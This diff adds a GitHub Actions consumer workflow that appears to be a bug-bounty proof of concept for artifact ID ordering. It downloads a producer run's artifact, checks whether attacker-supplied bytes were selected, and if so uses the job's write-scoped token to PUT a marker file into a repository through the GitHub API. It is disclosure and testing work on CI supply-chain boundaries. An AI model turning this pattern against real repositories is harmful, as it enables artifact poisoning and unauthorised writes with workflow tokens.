@@ -1,0 +1,39 @@
+name: Owned artifact id order consumer 20261211
+on:
+  workflow_run:
+    workflows:
+      - Owned artifact id order producer 20261211
+    types:
+      - completed
+permissions:
+  actions: read
+  contents: write
+jobs:
+  consume:
+    if: ${{ github.event.workflow_run.conclusion == 'success' }}
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v8
+        with:
+          name: h1-idorder-${{ github.event.workflow_run.id }}
+          run-id: ${{ github.event.workflow_run.id }}
+          repository: ${{ github.repository }}
+          github-token: ${{ github.token }}
+          path: observed
+      - name: Write owned marker only if attacker bytes selected
+        env:
+          GH_TOKEN: ${{ github.token }}
+          PRODUCER_RUN_ID: ${{ github.event.workflow_run.id }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, pathlib, urllib.request
+          value = pathlib.Path('observed/payload.txt').read_text()
+          selected = value == 'h1-owned-upload-control-20261127\n'
+          print('idorder_selected_attacker=' + str(selected).lower())
+          if selected:
+              path = 'probe/' + os.environ['PRODUCER_RUN_ID'] + '-artifact-idorder-effect.txt'
+              url = 'https://api.github.com/repos/broodkiller-2/h1-reusable-host-20261124/contents/' + path
+              body = json.dumps({'message':'Owned artifact ID order effect', 'content':base64.b64encode(b'OWNED_ARTIFACT_IDORDER_EFFECT_20261211\n').decode()}).encode()
+              req = urllib.request.Request(url, data=body, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'], 'Accept':'application/vnd.github+json', 'Content-Type':'application/json', 'User-Agent':'owned-artifact-boundary-test'})
+              with urllib.request.urlopen(req, timeout=15) as response: print('idorder_protected_write_status=' + str(response.status))
+          PY
